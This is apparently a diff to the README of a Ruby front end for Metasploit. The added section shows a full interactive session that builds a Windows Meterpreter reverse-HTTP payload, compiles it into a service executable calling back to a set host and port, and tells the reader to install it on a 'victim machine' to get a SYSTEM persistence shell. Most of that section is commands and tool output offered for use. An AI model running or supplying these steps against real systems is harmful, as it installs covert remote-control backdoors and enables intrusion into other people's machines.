@@ -1,10 +1,7 @@
 ## Start green-hat-suite  
-
 ```
-git clone https://github.com/Green-m/green-hat-suite.git
 cd green-hat-suite
 ruby greenhat.rb
-
 ```
 
 ![image](https://github.com/Green-m/green-hat-suite/blob/master/image/pic1.png)
@@ -19,6 +16,50 @@ set other advanced option, its format is like below :
 EnableStageEncoding=true StagerEncoder=x86/fnstenv_mov 
 ```
 
+## Generate Meterpreter service 
+```
+************************************************************************
+[*] windows/meterpreter/reverse_http			Windows Reverse HTTP Stager (wininet)
+[*] windows/meterpreter/reverse_https			Windows Reverse HTTPS Stager (wininet)
+[*] windows/meterpreter/reverse_tcp   			Reverse TCP Stager
+[*] windows/meterpreter/reverse_tcp_dns			Reverse TCP Stager (DNS)
+[*] windows/meterpreter/reverse_tcp_rc4			Reverse TCP Stager (RC4 Stage Encryption, Metasm)
+[*] windows/meterpreter/reverse_tcp_rc4_dns		Reverse TCP Stager (RC4 Stage Encryption DNS, Metasm)
+[*] windows/meterpreter/reverse_winhttp			Windows Reverse HTTP Stager (winhttp)
+[*] windows/meterpreter/reverse_winhttps		Windows Reverse HTTPS Stager (winhttp)
+[*] custom_payload					Load custom raw payload with file.
+************************************************************************
+[?] Choose payload:
+windows/meterpreter/reverse_http
+[?] Set reverse Host(Ip or DNS):
+8.8.8.8
+[?] Set reverse Port (default:5555):
+3333
+[?] Would you like it to be a service?(y/N)
+y
+[?] Set the service name: (default:Meterpreter)
+Somebad
+[?] Set the service display name: (default:Meterpreter Service)
+This is a evil service.
+[?] Set the service retry wait time: (default:5000, millisecond)
+10000
+[?] Set other option if you have (default:none):
+
+[~] Retrieve shellcode from metasploit..
+[*] Payload size: 1038 bytes
+[*] Compiler be used is  mingw32
+[~] Compiling Code To Exe..
+[+] Success: Generate at /root/Desktop/green-hat-git/green-hat-suite/7537c1f911e7eb80.exe
+[~] Cleaning tempfile..
+
+```
+On the victim machine, run the service exe by `install` parameter with UAC privilege, like this: 
+
+`7537c1f911e7eb80.exe install`
+
+Bingo! You will get a SYSTEM persistence shell.
+
+## Other options
 
 All the advanced options according to metasploit. 
 
